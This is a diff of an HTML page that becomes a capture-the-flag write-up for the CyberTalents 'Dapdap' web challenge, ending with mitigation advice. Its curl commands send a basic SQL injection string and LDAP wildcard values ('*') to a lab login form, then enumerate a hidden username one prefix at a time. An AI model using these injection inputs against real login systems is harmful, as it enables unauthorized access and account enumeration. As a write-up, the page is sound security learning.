@@ -4,14 +4,34 @@
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
   <meta name="theme-color" content="#07090d">
-  <meta name="description" content="CTF challenge write-up by Hussain Mohamed (humo8dy), with technical notes and investigation details.">
-  <title>CTF Write-up — humo8dy</title>
+  <meta name="description" content="Investigate authentication and LDAP-related behavior in a web challenge, then automate targeted enumeration with Python.">
+  <meta name="robots" content="index,follow">
+  <meta property="og:title" content="Dapdap — CyberTalents / Web | humo8dy">
+  <meta property="og:description" content="Investigate authentication and LDAP-related behavior in a web challenge, then automate targeted enumeration with Python.">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://humo8dy.github.io/ctfs/cybertalents/web/dapdap/">
+  <meta name="twitter:card" content="summary">
+  <link rel="canonical" href="https://humo8dy.github.io/ctfs/cybertalents/web/dapdap/">
+  <title>Dapdap — CyberTalents / Web | humo8dy</title>
+  <link rel="icon" type="image/svg+xml" href="/assets/images/favicon.svg">
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/assets/css/style.css?v=20261220-readable-arch">
-  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-toc-fix">
-  <script src="/assets/js/ctf-kb.js?v=20261229-toc-fix" defer></script>
+  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf">
+  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf">
+  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf" defer></script>
+  
+  <script>
+    window.MathJax = {
+      tex: {
+        inlineMath: [['\\(', '\\)'], ['$', '$']],
+        displayMath: [['\\[', '\\]'], ['$$', '$$']],
+        processEscapes: true
+      },
+      options: { skipHtmlTags: ['script', 'noscript', 'style', 'textarea', 'pre', 'code'] }
+    };
+  </script>
+  <script defer src="https://cdn.jsdelivr.net/npm/mathjax@3/es5/tex-chtml.js"></script>
 </head>
 <body class="kb-body" data-writeup-id="cybertalents-dapdap">
   <a class="skip-link" href="#kb-main">Skip to content</a>
@@ -19,35 +39,263 @@
     <div class="kb-topbar-inner">
       <a class="kb-brand" href="/" aria-label="Hussain Mohamed home">HM<span>/</span>HUMO8DY</a>
       <nav class="kb-top-nav" aria-label="Write-up navigation">
-        <a class="kb-home-link" href="/">Home</a><a href="/experience/">Experience</a><a href="/projects/">Projects</a>
-        <a class="kb-nav-active" href="/ctfs/" aria-current="page">CTFs</a><a href="/contact/">Contact</a>
+        <a class="kb-home-link" href="/">Home</a>
+        <a href="/experience/">Experience</a>
+        <a href="/projects/">Projects</a>
+        <a class="kb-nav-active" href="/ctfs/" aria-current="page">CTFs</a>
+        <a href="/contact/">Contact</a>
         <a href="https://github.com/humo8dy/CTF" target="_blank" rel="noopener noreferrer">Source repository ↗</a>
       </nav>
     </div>
   </header>
   <main class="kb-shell" id="kb-main">
-    <nav class="kb-breadcrumbs" id="kb-breadcrumbs" aria-label="Breadcrumb">
-      <a href="/">Home</a><span class="kb-crumb-sep">›</span><a href="/ctfs/">CTFs</a><span class="kb-crumb-sep">›</span><span>CyberTalents</span>
-    </nav>
+    <nav class="kb-breadcrumbs" id="kb-breadcrumbs" aria-label="Breadcrumb"><a href="/">Home</a><span class="kb-crumb-sep">›</span><a href="/ctfs/">CTFs</a><span class="kb-crumb-sep">›</span><span>CyberTalents</span><span class="kb-crumb-sep">›</span><a href="/ctfs/?category=Web">Web</a><span class="kb-crumb-sep">›</span><span class="kb-breadcrumb-current">Dapdap</span></nav>
     <section class="kb-writeup-top" aria-labelledby="kb-writeup-title">
-      <div class="kb-writeup-kicker" id="kb-writeup-kicker">CYBERTALENTS / CATEGORY</div>
-      <h1 id="kb-writeup-title">Loading write-up…</h1>
-      <p class="kb-writeup-summary" id="kb-writeup-summary">Loading the local Markdown source.</p>
-      <div class="kb-meta-bar" id="kb-meta-bar" aria-label="Write-up metadata"></div>
+      <div class="kb-writeup-kicker" id="kb-writeup-kicker">CYBERTALENTS / WEB</div>
+      <h1 id="kb-writeup-title">Dapdap</h1>
+      <p class="kb-writeup-summary" id="kb-writeup-summary">Investigate authentication and LDAP-related behavior in a web challenge, then automate targeted enumeration with Python.</p>
+      <div class="kb-meta-bar" id="kb-meta-bar" aria-label="Write-up metadata"><span class="kb-meta-item"><strong>PLATFORM</strong>CyberTalents</span><span class="kb-meta-item"><strong>CATEGORY</strong>Web</span><span class="kb-meta-item"><strong>DIFFICULTY</strong>Medium</span></div>
       <div class="kb-writeup-actions">
-        <a class="kb-raw-link" id="kb-raw-link" href="#" target="_blank" rel="noopener noreferrer">VIEW RAW MARKDOWN ON GITHUB</a>
-        <div class="kb-prev-next" aria-label="Previous and next write-ups"><span id="kb-previous"></span><span id="kb-next"></span></div>
+        <a class="kb-raw-link" id="kb-raw-link" href="https://github.com/humo8dy/CTF/blob/main/Cybertalents/Web/Dapdap/Dapdap.md" target="_blank" rel="noopener noreferrer">VIEW SOURCE MARKDOWN ON GITHUB</a>
+        <div class="kb-prev-next" aria-label="Previous and next write-ups"><span id="kb-previous"><a href="/ctfs/cybertalents/web/book-lover/">← Book Lover</a></span><span id="kb-next"><a href="/ctfs/cybertalents/web/f2up/">F2Up →</a></span></div>
       </div>
     </section>
     <section class="kb-article-layout" aria-label="Write-up contents">
-      <aside class="kb-toc"><h2>On this page / Contents</h2><nav class="kb-toc-list" id="kb-toc-list" aria-label="Table of contents"><span>Generating table of contents…</span></nav></aside>
-      <article class="kb-article">
-        <div class="kb-markdown" id="kb-markdown"><div class="kb-loading">Loading the write-up…</div></div>
+      <aside class="kb-toc">
+        <h2>On this page / Contents</h2>
+        <nav class="kb-toc-list" id="kb-toc-list" aria-label="Table of contents"><a href="#cybertalents-dapdap" data-target-id="cybertalents-dapdap" data-level="2">CyberTalents — Dapdap</a><a href="#challenge-overview" data-target-id="challenge-overview" data-level="2">Challenge Overview</a><a href="#1-initial-reconnaissance" data-target-id="1-initial-reconnaissance" data-level="2">1. Initial Reconnaissance</a><a href="#2-checking-common-web-paths" data-target-id="2-checking-common-web-paths" data-level="2">2. Checking Common Web Paths</a><a href="#3-understanding-the-login-response" data-target-id="3-understanding-the-login-response" data-level="2">3. Understanding the Login Response</a><a href="#4-a-sql-injection-check" data-target-id="4-a-sql-injection-check" data-level="2">4. A SQL Injection Check</a><a href="#5-identifying-ldap-wildcard-behavior" data-target-id="5-identifying-ldap-wildcard-behavior" data-level="2">5. Identifying LDAP Wildcard Behavior</a><a href="#6-testing-username-prefixes" data-target-id="6-testing-username-prefixes" data-level="2">6. Testing Username Prefixes</a><a href="#7-automating-prefix-enumeration" data-target-id="7-automating-prefix-enumeration" data-level="2">7. Automating Prefix Enumeration</a><div class="kb-toc-children"><a href="#requirements" data-target-id="requirements" data-level="3">Requirements</a><a href="#running-the-script" data-target-id="running-the-script" data-level="3">Running the script</a><a href="#important-implementation-detail" data-target-id="important-implementation-detail" data-level="3">Important implementation detail</a></div><a href="#8-extracting-the-flag" data-target-id="8-extracting-the-flag" data-level="2">8. Extracting the Flag</a><a href="#9-what-i-learned" data-target-id="9-what-i-learned" data-level="2">9. What I Learned</a><a href="#10-mitigation" data-target-id="10-mitigation" data-level="2">10. Mitigation</a><a href="#conclusion" data-target-id="conclusion" data-level="2">Conclusion</a></nav>
+      </aside>
+      <article class="kb-article" aria-labelledby="kb-writeup-title">
+        <div class="kb-markdown" id="kb-markdown"><h2 id="cybertalents-dapdap">CyberTalents — Dapdap</h2>
+<h2 id="challenge-overview">Challenge Overview</h2>
+<ul>
+<li><strong>Platform:</strong> CyberTalents Labs</li>
+<li><strong>Challenge:</strong> Dapdap</li>
+<li><strong>Category:</strong> Web Security</li>
+<li><strong>Difficulty:</strong> Medium</li>
+<li><strong>Objective:</strong> Find a way past the application's login door and recover the challenge flag.</li>
+<li><strong>Target:</strong> <code>http://cdcamxwl32pue3e6m5l3nq94bq36o5l3n1jwfqz6o-web.cybertalentslabs.com/</code></li>
+</ul>
+<blockquote>
+<p><strong>Note:</strong> The target above is the lab instance used during this investigation. Lab instances can change, so I keep the URL in one place in the enumeration script.</p>
+</blockquote>
+<h2 id="1-initial-reconnaissance">1. Initial Reconnaissance</h2>
+<p>I started by requesting the home page and saving its HTML for local inspection:</p>
+<div class="language-bash highlight">
+<span></span><code><span class="nb">export</span><span class="w"> </span><span class="nv">TARGET</span><span class="o">=</span><span class="s1">'http://cdcamxwl32pue3e6m5l3nq94bq36o5l3n1jwfqz6o-web.cybertalentslabs.com'</span>
+mkdir<span class="w"> </span>-p<span class="w"> </span>~/dapdap
+<span class="nb">cd</span><span class="w"> </span>~/dapdap
+curl<span class="w"> </span>-sS<span class="w"> </span>-D<span class="w"> </span>response-headers.txt<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>index.html
+</code></div>
+<p>The page returned <strong>HTTP 200 OK</strong>. The response identified the web server as <code>nginx/1.27.1</code>, and the HTML page title was <code>Identifier</code>.</p>
+<p>I inspected the page source:</p>
+<div class="language-bash highlight">
+<span></span><code>grep<span class="w"> </span>-nE<span class="w"> </span><span class="s1">'form|user_id|password|login|admin|secret'</span><span class="w"> </span>index.html
+</code></div>
+<p>The page contained a login form that submitted a <code>POST</code> request to <code>/</code> with these fields:</p>
+<div class="language-html highlight">
+<span></span><code><span class="p">&lt;</span><span class="nt">form</span> <span class="na">action</span><span class="o">=</span><span class="s">"/"</span> <span class="na">method</span><span class="o">=</span><span class="s">"POST"</span><span class="p">&gt;</span>
+  <span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"text"</span> <span class="na">name</span><span class="o">=</span><span class="s">"user_id"</span> <span class="p">/&gt;</span>
+  <span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"password"</span> <span class="na">name</span><span class="o">=</span><span class="s">"password"</span> <span class="p">/&gt;</span>
+  <span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"hidden"</span> <span class="na">name</span><span class="o">=</span><span class="s">"login"</span> <span class="na">value</span><span class="o">=</span><span class="s">"1"</span> <span class="p">/&gt;</span>
+<span class="p">&lt;/</span><span class="nt">form</span><span class="p">&gt;</span>
+</code></div>
+<p>A comment near the end of the HTML was especially interesting. It said that the administrator's username had been changed to something secret and difficult to guess. I treated this as the main challenge clue: the username itself was likely important.</p>
+<h2 id="2-checking-common-web-paths">2. Checking Common Web Paths</h2>
+<p>I checked a small set of common page names to see whether the application exposed a separate login, admin, user, or API endpoint:</p>
+<div class="language-bash highlight">
+<span></span><code><span class="k">for</span><span class="w"> </span>path<span class="w"> </span><span class="k">in</span><span class="w"> </span>admin<span class="w"> </span>admin.php<span class="w"> </span>login.php<span class="w"> </span>index.php<span class="w"> </span>users.php<span class="w"> </span>directory.php<span class="w"> </span>api.php<span class="p">;</span><span class="w"> </span><span class="k">do</span>
+<span class="w">    </span><span class="nb">printf</span><span class="w"> </span><span class="s1">'%-16s '</span><span class="w"> </span><span class="s2">"</span><span class="nv">$path</span><span class="s2">"</span>
+<span class="w">    </span>curl<span class="w"> </span>-sS<span class="w"> </span>-o<span class="w"> </span>/tmp/dapdap-response<span class="w"> </span><span class="se">\</span>
+<span class="w">      </span>-w<span class="w"> </span><span class="s1">'%{http_code} %{size_download}\n'</span><span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/</span><span class="nv">$path</span><span class="s2">"</span>
+<span class="k">done</span>
+</code></div>
+<p>The paths <code>/admin</code>, <code>/admin.php</code>, <code>/login.php</code>, <code>/users.php</code>, <code>/directory.php</code>, and <code>/api.php</code> returned <strong>404 Not Found</strong>. <code>/index.php</code> returned the same <code>Identifier</code> page as <code>/</code>.</p>
+<p>This suggested that the login logic was handled by the root page rather than by a separate login endpoint.</p>
+<h2 id="3-understanding-the-login-response">3. Understanding the Login Response</h2>
+<p>I first established a session and tested the visible guest credentials:</p>
+<div class="language-bash highlight">
+<span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span>-c<span class="w"> </span>cookies.txt<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>/dev/null
+
+curl<span class="w"> </span>-sS<span class="w"> </span>-b<span class="w"> </span>cookies.txt<span class="w"> </span>-c<span class="w"> </span>cookies.txt<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-X<span class="w"> </span>POST<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">'user_id=guest'</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">'password=guest'</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-d<span class="w"> </span><span class="s1">'login=1'</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-o<span class="w"> </span>guest-login.html
+
+grep<span class="w"> </span>-oE<span class="w"> </span><span class="s1">'Welcome [^&lt;]+'</span><span class="w"> </span>guest-login.html
+</code></div>
+<p>The response contained:</p>
+<div class="language-text highlight">
+<span></span><code>Welcome guest
+</code></div>
+<p>I then sent an invalid username and password:</p>
+<div class="language-bash highlight">
+<span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span>-c<span class="w"> </span>invalid-cookies.txt<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>/dev/null
+
+curl<span class="w"> </span>-sS<span class="w"> </span>-b<span class="w"> </span>invalid-cookies.txt<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-X<span class="w"> </span>POST<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">'user_id=invaliduser'</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">'password=wrong'</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-d<span class="w"> </span><span class="s1">'login=1'</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-o<span class="w"> </span>invalid-login.html
+
+grep<span class="w"> </span>-oE<span class="w"> </span><span class="s1">'Welcome [^&lt;]+|Credentials are wrong!'</span><span class="w"> </span>invalid-login.html
+</code></div>
+<p>The response contained:</p>
+<div class="language-text highlight">
+<span></span><code>Credentials are wrong!
+</code></div>
+<p>These tests established a useful response difference: successful authentication produced a <code>Welcome ...</code> message, while rejected credentials produced <code>Credentials are wrong!</code>.</p>
+<h2 id="4-a-sql-injection-check">4. A SQL Injection Check</h2>
+<p>Because the login form accepted user-controlled fields, I briefly checked whether a basic SQL injection string changed the result:</p>
+<div class="language-bash highlight">
+<span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span>-b<span class="w"> </span>invalid-cookies.txt<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-X<span class="w"> </span>POST<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s2">"user_id=' OR '1'='1' -- -"</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">'password=wrong'</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-d<span class="w"> </span><span class="s1">'login=1'</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-o<span class="w"> </span>sql-test.html
+
+grep<span class="w"> </span>-oE<span class="w"> </span><span class="s1">'Welcome [^&lt;]+|Credentials are wrong!'</span><span class="w"> </span>sql-test.html
+</code></div>
+<p>The application returned <code>Credentials are wrong!</code>. The response was a normal HTML page, with no visible SQL or PHP error. This particular SQL-style payload did not bypass the login, so I did not treat SQL injection as the solution.</p>
+<h2 id="5-identifying-ldap-wildcard-behavior">5. Identifying LDAP Wildcard Behavior</h2>
+<p>The challenge's username hint made it important to test how the application handled special characters. I submitted an asterisk in both form fields, using a fresh session:</p>
+<div class="language-bash highlight">
+<span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span>-c<span class="w"> </span>ldap-cookies.txt<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>/dev/null
+
+curl<span class="w"> </span>-sS<span class="w"> </span>-b<span class="w"> </span>ldap-cookies.txt<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-X<span class="w"> </span>POST<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">'user_id=*'</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">'password=*'</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-d<span class="w"> </span><span class="s1">'login=1'</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-o<span class="w"> </span>wildcard-test.html
+
+grep<span class="w"> </span>-oE<span class="w"> </span><span class="s1">'Welcome [^&lt;]+|Credentials are wrong!'</span><span class="w"> </span>wildcard-test.html
+</code></div>
+<p>The response was:</p>
+<div class="language-text highlight">
+<span></span><code>Welcome *
+</code></div>
+<p>This was the important behavior. The asterisk was being treated as a wildcard by the authentication check, consistent with an LDAP filter rather than a normal literal username comparison.</p>
+<p>I could now use the login response as a <strong>boolean oracle</strong>:</p>
+<ul>
+<li>A <code>Welcome ...</code> response meant the supplied username pattern matched.</li>
+<li><code>Credentials are wrong!</code> meant that pattern did not match with the wildcard password.</li>
+</ul>
+<p>The wildcard password was important. Earlier tests that used a wrong literal password could not tell me whether a username existed, because the password check could still fail.</p>
+<h2 id="6-testing-username-prefixes">6. Testing Username Prefixes</h2>
+<p>I tested several candidate prefixes with <code>password=*</code>. The first batch included <code>admin*</code>, <code>g*</code>, <code>gu*</code>, <code>gue*</code>, and <code>guest*</code>.</p>
+<p>The shell initially expanded unquoted patterns such as <code>a*</code> and <code>g*</code> into local filenames. I corrected this by disabling pathname expansion with <code>set -f</code> and placing each pattern in quotes:</p>
+<div class="language-bash highlight">
+<span></span><code><span class="nb">set</span><span class="w"> </span>-f
+
+<span class="k">for</span><span class="w"> </span>prefix<span class="w"> </span><span class="k">in</span><span class="w"> </span><span class="s1">'a*'</span><span class="w"> </span><span class="s1">'ad*'</span><span class="w"> </span><span class="s1">'adm*'</span><span class="w"> </span><span class="s1">'admin*'</span><span class="w"> </span><span class="s1">'g*'</span><span class="w"> </span><span class="s1">'gu*'</span><span class="w"> </span><span class="s1">'gue*'</span><span class="w"> </span><span class="s1">'guest*'</span><span class="p">;</span><span class="w"> </span><span class="k">do</span>
+<span class="w">    </span><span class="nb">printf</span><span class="w"> </span><span class="s1">'%-10s '</span><span class="w"> </span><span class="s2">"</span><span class="nv">$prefix</span><span class="s2">"</span>
+
+<span class="w">    </span>curl<span class="w"> </span>-sS<span class="w"> </span>-b<span class="w"> </span>ldap-cookies.txt<span class="w"> </span><span class="se">\</span>
+<span class="w">      </span>-X<span class="w"> </span>POST<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span><span class="se">\</span>
+<span class="w">      </span>--data-urlencode<span class="w"> </span><span class="s2">"user_id=</span><span class="nv">$prefix</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+<span class="w">      </span>--data-urlencode<span class="w"> </span><span class="s1">'password=*'</span><span class="w"> </span><span class="se">\</span>
+<span class="w">      </span>-d<span class="w"> </span><span class="s1">'login=1'</span><span class="w"> </span><span class="p">|</span>
+<span class="w">      </span>grep<span class="w"> </span>-oE<span class="w"> </span><span class="s1">'Welcome [^&lt;]+|Credentials are wrong!'</span>
+<span class="k">done</span>
+
+<span class="nb">set</span><span class="w"> </span>+f
+</code></div>
+<p>The <code>g*</code>, <code>gu*</code>, <code>gue*</code>, and <code>guest*</code> patterns matched the known guest account. The <code>admin*</code> pattern did not match. This prevented me from mistaking the known guest account for the administrator.</p>
+<p>I then tested the first character across lowercase letters, uppercase letters, and digits. The positive results included <code>g*</code>, <code>m*</code>, and <code>x*</code> (and their uppercase equivalents). Since <code>g*</code> was already explained by the guest account, I investigated the <code>x*</code> branch.</p>
+<p>The next prefix tests narrowed the branch as follows:</p>
+<div class="language-text highlight">
+<span></span><code>x*    -&gt; match
+xx*   -&gt; match
+xxx*  -&gt; match
+xxxf* -&gt; match
+</code></div>
+<p>At this point, continuing manually one character at a time would be repetitive. I automated the prefix checks.</p>
+<h2 id="7-automating-prefix-enumeration">7. Automating Prefix Enumeration</h2>
+<p>I used a separate Python script so that the enumeration logic would not be mixed into the write-up. The script is provided as <a href="https://github.com/humo8dy/CTF/blob/main/Cybertalents/Web/Dapdap/ldap_enum.py" target="_blank" rel="noopener noreferrer"><code>ldap_enum.py</code></a>.</p>
+<p>The script:</p>
+<ol>
+<li>Starts from a prefix already found during manual testing.</li>
+<li>Tries each character in a defined candidate character set.</li>
+<li>Sends <code>user_id=&lt;prefix&gt;*</code> and <code>password=*</code> to the login form.</li>
+<li>Treats the <code>Welcome ...</code> response as a positive match.</li>
+<li>Recursively explores every matching extension.</li>
+<li>Checks whether a prefix is also a complete username.</li>
+<li>Stops exploring a branch when no additional character matches, with a maximum-length limit as a safeguard.</li>
+</ol>
+<h3 id="requirements">Requirements</h3>
+<p>I used Python 3 and the <code>requests</code> package. On Kali or another Debian-based system, I can install the package with:</p>
+<div class="language-bash highlight">
+<span></span><code>sudo<span class="w"> </span>apt<span class="w"> </span>update
+sudo<span class="w"> </span>apt<span class="w"> </span>install<span class="w"> </span>python3-requests
+</code></div>
+<h3 id="running-the-script">Running the script</h3>
+<p>Save <code>ldap_enum.py</code> in the same directory as this Markdown file, review the <code>TARGET</code> value at the top, then run:</p>
+<div class="language-bash highlight">
+<span></span><code>python3<span class="w"> </span>ldap_enum.py
+</code></div>
+<p>During this investigation I started the automated search from the previously confirmed prefix <code>xxxf</code>. The script found further matching extensions and eventually identified a complete username candidate. The exact value is intentionally hidden in the spoiler section below.</p>
+<h3 id="important-implementation-detail">Important implementation detail</h3>
+<p>The script uses <code>requests</code> to send form data, so characters such as <code>{</code>, <code>}</code>, <code>*</code>, and <code>#</code> are URL-encoded correctly. This avoids shell wildcard expansion and reduces mistakes when testing special characters.</p>
+<h2 id="8-extracting-the-flag">8. Extracting the Flag</h2>
+<p>The recovered username contained a flag-shaped string surrounded by extra characters. I separated the flag-shaped portion from the surrounding username padding.</p>
+<p>I then performed a final check by submitting the complete recovered username with <code>password=*</code>. The response was a <code>Welcome ...</code> message containing the full submitted username. This confirmed that the complete candidate matched the application's authentication filter.</p>
+<blockquote>
+<p>The lab's acceptance of the extracted flag should be checked on the CyberTalents challenge page. A successful <code>Welcome ...</code> response confirms the matching username candidate; it does not, by itself, prove that the platform has accepted the extracted flag.</p>
+</blockquote>
+<details>
+<summary><strong>Spoiler — recovered username (click to reveal)</strong></summary>
+
+<div class="language-text highlight">
+<span></span><code>xxxflag{xxxxxx_xxxxxxxxx_xxxx}xxx
+</code></div>
+
+</details>
+
+<details>
+<summary><strong>Spoiler — extracted flag (click to reveal)</strong></summary>
+
+<div class="language-text highlight">
+<span></span><code>flag{REDACTED}
+</code></div>
+
+</details>
+
+<h2 id="9-what-i-learned">9. What I Learned</h2>
+<ul>
+<li><strong>Read the source code and comments.</strong> The HTML comment pointed directly toward the administrator's username and gave a useful direction for the investigation.</li>
+<li><strong>Understand the application's response behavior.</strong> A clear difference between successful and failed login messages can provide a useful true/false signal.</li>
+<li><strong>LDAP uses wildcard matching.</strong> In an LDAP filter, <code>*</code> can match arbitrary characters. If user input is inserted into an LDAP filter without proper escaping, it may allow an attacker to test username patterns.</li>
+<li><strong>A wildcard password can isolate the username test.</strong> A wrong literal password would make the result ambiguous. Using the observed wildcard behavior for the password allowed the username prefix to be tested separately.</li>
+<li><strong>Quote shell patterns.</strong> Bash may expand <code>*</code> before a command receives it. Quoting the value or disabling pathname expansion prevents local filenames from replacing the intended test pattern.</li>
+<li><strong>Automate repetitive enumeration carefully.</strong> A bounded recursive script is easier to manage than manually testing every character, and it can explore multiple matching branches.</li>
+</ul>
+<h2 id="10-mitigation">10. Mitigation</h2>
+<p>To prevent this type of issue in a real application:</p>
+<ul>
+<li>Escape or safely parameterize user-controlled values before placing them into LDAP filters.</li>
+<li>Do not concatenate raw form input into LDAP filter strings.</li>
+<li>Use a well-tested LDAP library and its filter-escaping functions.</li>
+<li>Avoid exposing authentication details through distinguishable response messages where they are not needed.</li>
+<li>Apply rate limits and monitoring to repeated authentication attempts.</li>
+</ul>
+<h2 id="conclusion">Conclusion</h2>
+<p>The intended path was to inspect the page source, notice the unusual-username clue, test the login behavior, identify LDAP wildcard matching, and automate username-prefix enumeration. The discovered username contained the challenge's flag-shaped value, which I extracted and then checked against the challenge platform.</p>
+<hr>
+<p><strong>Files in this write-up:</strong></p>
+<ul>
+<li><code>Dapdap.md</code> — walkthrough, command history, observations, and analysis.</li>
+<li><code>ldap_enum.py</code> — standalone prefix-enumeration script.</li>
+</ul></div>
         <div class="kb-article-end"><a href="/ctfs/">← BACK TO CTF EXPLORER</a><a href="https://github.com/humo8dy/CTF" target="_blank" rel="noopener noreferrer">SOURCE REPOSITORY ↗</a></div>
       </article>
     </section>
   </main>
-  <footer class="kb-footer"><div class="kb-shell kb-footer-inner"><span>HUMO8DY / CTF KNOWLEDGE BASE</span><span>CHALLENGE NOTES · TECHNICAL EVIDENCE · REDACTED FLAGS</span><a href="/ctfs/">ALL CTFs ↑</a></div></footer>
+  <footer class="kb-footer"><div class="kb-shell kb-footer-inner"><span>HUMO8DY / CTF KNOWLEDGE BASE</span><span>DOCUMENT THE PROCESS · UNDERSTAND THE WEAKNESS · LEARN THE DEFENSE</span><a href="/ctfs/">ALL CTFs ↑</a></div></footer>
   <div class="kb-toast" id="kb-toast" role="status" aria-live="polite"></div>
 </body>
 </html>
